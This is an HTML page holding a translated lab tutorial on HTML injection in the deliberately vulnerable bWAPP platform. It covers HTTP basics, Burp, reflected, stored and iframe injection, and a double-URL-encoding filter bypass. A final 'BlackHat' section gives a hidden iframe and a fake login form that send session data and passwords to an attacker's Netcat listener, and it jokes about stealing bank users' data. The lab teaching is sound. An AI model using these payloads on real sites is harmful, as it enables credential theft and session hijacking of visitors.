@@ -1,0 +1,256 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>OWASP Top 10: injection, part 1 · Ahmed Attia</title>
+<link rel="stylesheet" href="../../style.css">
+</head>
+<body>
+
+<header>
+  <h1>OWASP Top 10: injection, part 1</h1>
+  <p>by Ahmed Attia (MrLimbo) · August 2019 · English translation of the <a href="./">Arabic original</a></p>
+</header>
+
+<main class="article">
+<p><b>Contents:</b></p>
+<ol>
+<li>Burp &amp; Proxy</li>
+<li>HTTP Protocol</li>
+<li>HTTP Request &amp; Response Message</li>
+<li>HTML Injection - Reflected (GET) low &amp; medium</li>
+<li>HTML Injection - Reflected (POST) low &amp; medium</li>
+<li>HTML Injection - Reflected (Current URL) low</li>
+<li>HTML Injection - Stored (Blog) low</li>
+<li>iFrame Injection low</li>
+<li>Use HTML injection as a BlackHat Hacker</li>
+</ol>
+<p>In this post we'll finish the HTML injection part, but we'll need some practice on each case in detail throughout this series, so you should set up a small lab to practice in. After a lot of searching, I found the best option to help us practice: "<a href="http://www.vulnerablewebapps.org/">vulnerablewebapps</a>".</p>
+<p>In short, it's a virtual machine that contains the best-known vulnerable web application platforms.</p>
+<pre dir="ltr"><code>VMWare Ubuntu 18.04 server appliance .
+
+user:va
+PASS: vulnerablewebapps</code></pre>
+<p>All you have to do is start it, open it from a browser and get to work. Or you can download just the platform you want and run it on your own system.</p>
+<p>We'll start with an overview of the best-known tool in web application security.</p>
+<h2>Burp Suite</h2>
+<img alt="Burp Suite logo" loading="lazy" src="img-01.jpg"/>
+<p>Burp Suite, or just Burp, is a tool for testing the security of web applications. It's written in Java and developed by PortSwigger Web Security.</p>
+<p>It comes in three editions: a free Community edition, a Professional edition and an Enterprise edition, which you can buy after a trial.</p>
+<p>It has about 9 tools, such as: proxy server, scanner and intruder, also spider, a repeater, a decoder, a comparer, an extender and a sequencer.</p>
+<p>But the most important one is the HTTP proxy, and that's what we'll use for now. Its job is to sit in the middle between you and the site, so you can change the requests you send to the site. You can download the tool from its official site: <a href="https://portswigger.net/burp">portswigger</a>.</p>
+<p>You'll also need a browser like Firefox with the <a href="https://addons.mozilla.org/en-US/firefox/addon/foxyproxy-standard/?src=search">FoxyProxy</a> add-on, to switch the proxy to Burp when you need it.</p>
+<img alt="FoxyProxy settings" loading="lazy" src="img-02.png"/>
+<p>First, let's understand some web basics.</p>
+<h2>What is the HTTP protocol?</h2>
+<p>It's the most widely used internet protocol in the world. It manages communication between a computer and a web server, by sending HTTP requests and receiving HTTP responses.</p>
+<p>There are three main things you should know about HTTP first:</p>
+<p><b>1. Connectionless protocol:</b><br/>
+After the computer sends a request to the server, the connection between them is closed until the server responds.</p>
+<p><b>2. HTTP can deliver any sort of data:</b><br/>
+HTTP can carry any kind of data, as long as both sides can read and exchange it.</p>
+<p><b>3. HTTP is stateless:</b><br/>
+When the computer connects to the server, they only know each other during the current connection. When the connection closes and opens again, they have to identify each other all over again. That's why cookies were invented: to keep the connection's state, even while you move between pages.</p>
+<p>So how does communication over HTTP work? It has two main parts: the request and the response.</p>
+<p><u>Request-Response Cycle</u></p>
+<img alt="Request-response cycle diagram" loading="lazy" src="img-03.png"/>
+<p>When you want to start talking to the server, the user first sends an HTTP request message. The server receives the request, processes it, then sends a reply back to the user: the HTTP response message.</p>
+<h3>1. HTTP Request Message</h3>
+<p>So what is a request message made of? It's usually the request the user sends to the server, and it's made of:</p>
+<img alt="HTTP request structure" loading="lazy" src="img-04.png"/>
+<ul>
+<li><b>Method</b></li>
+</ul>
+<p>Simply put, it's like the order the user gives the server: fetch this page, or even delete that, and so on. These are the most common methods we'll run into:</p>
+<img alt="HTTP methods" loading="lazy" src="img-05.png"/>
+<p>We'll understand how each of them works, but for HTML injection we'll focus on GET and POST. They're the reason we're explaining this part in the first place.</p>
+<p><b>GET</b><br/>
+In short, it's used with URLs. Its main job is to fetch the page the user wants. For example:</p>
+<pre dir="ltr"><code>GET /index.php HTTP/1.1
+
+Host: www.nakerah.net</code></pre>
+<p><b>POST</b><br/>
+In short, it's used more for user input sent to the server.</p>
+<pre dir="ltr"><code>POST /index.php?login/login HTTP/1.1
+
+Host: www.nakerah.net
+
+login=admin&amp;register=0&amp;password=admin</code></pre>
+<p>For example, here I opened Nakerah.net and just logged in with the username and password admin. This is what the request looked like when I intercepted it.</p>
+<p>So how do I get to see this, and know whether a request is GET, POST and so on? With something that sits in the middle between the browser and the site, like a proxy. In my case I used Burp Suite.</p>
+<ul>
+<li><b>URL</b>: the link the method is applied to.</li>
+<li><b>HTTP version</b>: the two best-known are HTTP/1.0 and HTTP/1.1. The only difference is that one closes the connection after each request, and the newer one, HTTP/1.1, keeps it open.</li>
+</ul>
+<h3>2. HTTP Response Message</h3>
+<p>This is the reply the server sends back to you.</p>
+<img alt="HTTP response structure" loading="lazy" src="img-06.png"/>
+<p>What matters most to us here is the status code. These are its types:</p>
+<img alt="HTTP status codes" loading="lazy" src="img-07.png"/>
+<p>OK, let's stop for a moment and see what all this has to do with HTML injection.</p>
+<p>Earlier I asked you to get an environment to practice in, and I chose vulnerablewebapps. We'll start with the bWAPP platform.</p>
+<p><i><u>You can download any of these web servers from their own sites.</u></i></p>
+<p>After opening the platform, we find the vulnerabilities we defined earlier, listed under A1, "the most common security risks".</p>
+<p>Now that we understand GET and POST and how they work, let's try working with them at a more advanced level.</p>
+<img alt="bWAPP vulnerability list" loading="lazy" src="img-08.png"/>
+<h2>HTML Injection - Reflected (GET) low</h2>
+<p>After choosing HTML injection – Reflected (GET) and setting the difficulty to "low", we get two fields for a first name and a last name. Let's see how to deal with them.</p>
+<p>Let's try testing by hand:</p>
+<img alt="Screenshot" loading="lazy" src="img-09.png"/>
+<p>When you enter the first and last name, they're printed as is. Let's look at it in Burp.</p>
+<img alt="Screenshot" loading="lazy" src="img-10.png"/>
+<pre dir="ltr"><code>GET /bWAPP/htmli_get.php?firstname=nakerah&amp;lastname=network&amp;form=submit HTTP/1.1</code></pre>
+<p>Let's try changing the value of the variable, the name, before it's sent to the site.</p>
+<pre dir="ltr"><code>GET /bWAPP/htmli_get.php?firstname=&lt;h1&gt;nakerah&lt;/h1&gt;&amp;lastname=network&amp;form=submit HTTP/1.1</code></pre>
+<img alt="Screenshot" loading="lazy" src="img-11.png"/>
+<img alt="Screenshot" loading="lazy" src="img-12.png"/>
+<p>There's the effect: it worked. But that was with nothing standing in our way. Let's raise the difficulty a bit and understand the mechanism behind it. Before that, remember the ways we mentioned for finding vulnerabilities: your own manual testing, a vulnerability scanner, or reviewing the source code if you have it.</p>
+<p><b>Code review:</b></p>
+<p>You'll find this challenge's code at this path:</p>
+<pre dir="ltr"><code>bWAPP/ htmli_get.php</code></pre>
+<img alt="Screenshot of the source code" loading="lazy" src="img-13.png"/>
+<p>We can see that at level 0 there's no input validation at all. That's why we didn't run into any problems.</p>
+<hr/>
+<h2>HTML Injection - Reflected (GET) Medium</h2>
+<p>Let's see what happens when we raise the difficulty to medium.</p>
+<img alt="Screenshot" loading="lazy" src="img-14.png"/>
+<p>Repeating exactly the same steps, but with the level set to medium, we see the tags printed as is!! So where's the problem? Right-click and choose view-source to inspect the page's code.</p>
+<img alt="Screenshot" loading="lazy" src="img-15.png"/>
+<p>We see the payload changed from:</p>
+<pre dir="ltr"><code>Welcome &lt;h1&gt;nakerah2&lt;/h1&gt; network2</code></pre>
+<p>to:</p>
+<pre dir="ltr"><code>Welcome &amp;lt;h1&amp;gt;nakerah2&amp;lt;/h1&amp;gt; network2</code></pre>
+<p>The difference is that the <code>&lt;&gt;</code> characters were encoded. So let's see how we can get past this filter.</p>
+<p>Let's URL-encode the payload, either with Burp or online.</p>
+<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+<pre dir="ltr"><code>URL Encoding
+%3c%68%31%3e%6e%61%6b%65%72%61%68%32%3c%2f%68%31%3e</code></pre>
+<pre dir="ltr"><code>URL Encoding*2
+%25%33%63%25%36%38%25%33%31%25%33%65%25%36%65%25%36%31%25%36%62%25%36%35%25%37%32%25%36%31%25%36%38%25%33%32%25%33%63%25%32%66%25%36%38%25%33%31%25%33%65</code></pre>
+<p>After URL-encoding the payload and changing the request, it looks like this:</p>
+<img alt="Screenshot" loading="lazy" src="img-16.png"/>
+<p>But nothing changed...</p>
+<p>Notice, though, that it decoded the payload and showed it in its original form. That tells us the filter decodes the input.</p>
+<img alt="Screenshot" loading="lazy" src="img-17.png"/>
+<p>OK, let's try encoding the payload twice, so that if it decodes once, it still won't find any of the <code>&lt;&gt;</code> characters it's looking for.</p>
+<img alt="Screenshot" loading="lazy" src="img-18.png"/>
+<p>The change really was applied to the page, and we got past the filter.</p>
+<img alt="Screenshot" loading="lazy" src="img-19.png"/>
+<p>Now let's review the source code to confirm this, at the same path as in the low level, but this time with a filter.</p>
+<img alt="Screenshot of the source code" loading="lazy" src="img-20.png"/>
+<p>At the medium level it uses a filter. This time let's check how that filter, the function that does the encoding, works. We find it in the file called:</p>
+<pre dir="ltr"><code>functions_external.php</code></pre>
+<p>Here's the filter:</p>
+<img alt="Screenshot of the filter function" loading="lazy" src="img-21.png"/>
+<p>It really does change the <code>&lt;&gt;</code> characters into what you see. And since this is a training platform, the way to pass this level is written below as a comment: encode the payload twice, which is exactly what we found together.</p>
+<p>Now let's move on to something a bit more advanced. Remember that everything we've sent so far uses GET, so it can be injected straight into the URL.</p>
+<h2>HTML Injection - Reflected (POST) low</h2>
+<p>For the POST part: when we set the platform to POST and low and fill in the fields, we see the request is now POST instead of GET. The only difference is that with GET, the variable went in the URL and was sent to the site in the request.</p>
+<img alt="Screenshot" loading="lazy" src="img-22.png"/>
+<p>I changed it to the payload:</p>
+<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+<p>And as usual, it worked.</p>
+<img alt="Screenshot" loading="lazy" src="img-23.png"/>
+<p>OK, let's look at the medium level.</p>
+<img alt="Screenshot" loading="lazy" src="img-24.png"/>
+<p>I used the same payload, URL-encoded twice.</p>
+<img alt="Screenshot" loading="lazy" src="img-25.png"/>
+<p>It worked too... The idea is the same: it's all about getting past the filter.</p>
+<h2>HTML Injection - Reflected (URL)</h2>
+<p>Here we don't have any clear input fields. So let's try changing the only input we have: the URL.</p>
+<p>There's no input field, but notice there's some kind of function that prints the current link on the page.</p>
+<img alt="Screenshot" loading="lazy" src="img-26.png"/>
+<p>I'll try adding words to the link to see what changes, and decide how to handle it from there.</p>
+<img alt="Screenshot" loading="lazy" src="img-27.png"/>
+<pre dir="ltr"><code>http://192.168.1.12/bWAPP/htmli_current_url.php
+http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
+<img alt="Screenshot" loading="lazy" src="img-28.png"/>
+<p>The word was printed. Now let's see if we can inject a payload.</p>
+<img alt="Screenshot" loading="lazy" src="img-29.png"/>
+<p>Then…</p>
+<img alt="Screenshot" loading="lazy" src="img-30.png"/>
+<p>Done. The lesson from this one: always inspect the requests and responses going to and from the site, so you really understand how the page works.</p>
+<h2>HTML Injection - Stored (Blog)</h2>
+<p>This is the most dangerous of all the types so far, because you don't need to send the payload to the victim. It's stored on the server itself, like a comment, so anyone who opens the page gets the payload automatically.</p>
+<p>When you type text and click Submit, it's saved in the page's database. Let's try intercepting the request and changing it.</p>
+<img alt="Screenshot" loading="lazy" src="img-31.png"/>
+<p>First, as always, the text was saved without any problem. Let's intercept the request and add some tags.</p>
+<img alt="Screenshot" loading="lazy" src="img-32.png"/>
+<p>The <code>entry</code> variable holds the value we typed in the text box. This is also a POST request to the server, and as we said earlier, it sends data this way rather than requesting a page like GET.</p>
+<p>After putting the payload "in the <code>entry</code> variable on the last line":</p>
+<img alt="Screenshot" loading="lazy" src="img-33.png"/>
+<img alt="Screenshot" loading="lazy" src="img-34.png"/>
+<p>The payload was stored on the page. It will hit anyone who visits, and you don't have to send it to them.</p>
+<p>The last type for today is:</p>
+<h2>iFrame Injection</h2>
+<p>First, what's an iframe? It's the HTML <code>&lt;iframe&gt;</code> tag, which shows a given file from the server, and it looks like this:</p>
+<pre dir="ltr"><code>&lt;iframe src="demo_iframe.htm" height="200" width="300"&gt;&lt;/iframe&gt;</code></pre>
+<p>It's made of the file's path and its size on the screen. In our case, this is the link:</p>
+<pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250</code></pre>
+<img alt="Screenshot" loading="lazy" src="img-35.png"/>
+<p>There's a variable called <code>ParamUrl</code> that shows the file robots.txt from the current path, at 250×250.</p>
+<p>What's on your mind now is that if we change the path, we can open any file on the server. That's a very good guess, but how will you know the names and paths of files on the server? That's where fuzzers come in. The most widely used one is DirBuster.</p>
+<p>To save time, I uploaded an image to the server myself. Let's display it:</p>
+<img alt="Screenshot" loading="lazy" src="img-36.png"/>
+<p>It's displayed. You could also upload a file like shell.php to the server, and opening it would give you remote code execution and control of the server. You could make a simple connection with Netcat to get shell access on your machine and run commands on the server directly from your computer.</p>
+<p>But we haven't covered that yet. All we care about now is how to do HTML injection.</p>
+<p>You can try plain HTML injection without uploading anything to the server. Let's see how. When we inspect the page's source, we find this:</p>
+<img alt="Screenshot of the page source" loading="lazy" src="img-37.png"/>
+<p>And this is the original link:</p>
+<pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250</code></pre>
+<p>What happens if we try putting input into the GET request, that is, through the link, like this:</p>
+<pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250nakerah</code></pre>
+<p>Nothing is printed on the screen yet, but let's see what happens behind the scenes.</p>
+<img alt="Screenshot of the page source" loading="lazy" src="img-38.png"/>
+<p>Hmm, as you can see, we can't print the word as long as the page's HTML isn't well-formed. So let's see what we can do here. The answer is always to keep the page's HTML valid.</p>
+<p>So I'll close the first iframe, open a new one at the end, and write my payload in the middle.</p>
+<pre dir="ltr"><code>192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;</code></pre>
+<pre dir="ltr"><code>&lt;/div&gt;
+
+&lt;div id="main"&gt;
+
+    &lt;h1&gt;iFrame Injection&lt;/h1&gt;
+
+    &lt;iframe frameborder="0" src="robots.txt" height="250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;" width="250"&gt;&lt;/iframe&gt;
+
+&lt;/div&gt;</code></pre>
+<img alt="Screenshot" loading="lazy" src="img-39.png"/>
+<p>That one worked too :)</p>
+<h2>Use HTML injection like a BlackHat Hacker</h2>
+<p>Let's look at some of the damage HTML injection can do in a black hat hacker's hands. Here's an example with the most harmful type: stored.</p>
+<img alt="Screenshot" loading="lazy" src="img-40.png"/>
+<p>I started Netcat ("nc") listening for connections on port 1234, so it receives anything that comes to that port. For reference, the Kali machine's address is 192.168.1.8.</p>
+<img alt="Screenshot" loading="lazy" src="img-41.png"/>
+<pre dir="ltr"><code>&lt;iframe src="http://192.168.1.8:1234/shell.html" height="0" width="0"&gt;&lt;/iframe&gt;</code></pre>
+<p>And there's the payload. Now let's see the result.</p>
+<img alt="Screenshot" loading="lazy" src="img-42.png"/>
+<p>:) As you can see, all the session information was sent to Netcat. We also got the user agent and other important information, and you'll get the data of anyone who visits the site.</p>
+<p>Let's try something better. I'll open a connection again the same way, then...</p>
+<img alt="Screenshot" loading="lazy" src="img-43.png"/>
+<p>I changed the page and added some input fields, like username and password.</p>
+<pre dir="ltr"><code>&lt;form name="login" action="http://192.168.1.8:1234/shell.html"&gt;
+&lt;div&gt;
+    &lt;label for="username"&gt;Username:&lt;/label&gt;
+    &lt;input type="text" id="username" name="username"&gt;
+&lt;/div&gt;
+&lt;div&gt;
+    &lt;label for="pass"&gt;Password &lt;/label&gt;
+    &lt;input type="password" id="pass" name="password" &gt;
+&lt;/div&gt;
+&lt;input type="submit" value="Sign in"&gt;
+&lt;/form&gt;</code></pre>
+<img alt="Screenshot" loading="lazy" src="img-44.png"/>
+<p>As you can see, all the data was sent to it ☺. That's why some sites pay money for a vulnerability, and other sites pay many times more for the same one.</p>
+<p>If you found a vulnerability like this in a bank, you could "borrow" :3 a user's data, and the danger is that this user has money. On another site that isn't as sensitive, you could have the same effect, but the difference is it's not a site that handles sensitive data, like a bank for example.</p>
+<img alt="Screenshot" loading="lazy" src="img-45.png"/>
+<p>Banks and companies like PayPal pay around $20,000 for XSS vulnerabilities. But even elsewhere, it could still get you the site admin's information, and so on.</p>
+<p>We'll talk about XSS soon, God willing. It follows exactly the same approach we explained here, but instead of injecting HTML we'll work with JavaScript.</p>
+</main>
+
+<footer>
+  <a href="../../">HOME</a> • <a href="../../#articles">ARTICLES</a> • <a href="https://nakerah.net/community/resources/01-owasp_top10-injection-part-1.266/">ORIGINAL ON NAKERAH</a>
+</footer>
+
+</body>
+</html>
